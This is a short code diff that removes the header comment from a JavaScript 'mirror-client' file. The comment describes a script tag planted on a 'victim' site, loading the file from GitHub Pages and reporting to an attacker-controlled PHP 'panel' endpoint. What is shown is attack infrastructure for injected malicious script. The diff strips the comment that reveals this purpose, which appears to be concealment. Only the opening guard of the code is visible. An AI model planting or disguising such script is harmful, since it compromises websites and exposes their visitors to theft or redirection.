@@ -1,14 +1,4 @@
-/*
- * GitHub-hosted controller for the mirror bridge.
- *
- * Planted stub on the victim:
- *   <script src="https://<github-user>.github.io/<repo>/mirror-client.js"></script>
- *
- * The PHP decision endpoint stays on the panel host. Either edit ENDPOINT
- * below, or override it per stub with:
- *   <script src="https://<github-user>.github.io/<repo>/mirror-client.js"
- *           data-endpoint="https://your-panel.example/mirror"></script>
- */
+
 (function () {
   if (window.__MX__) { return; }
   window.__MX__ = true;
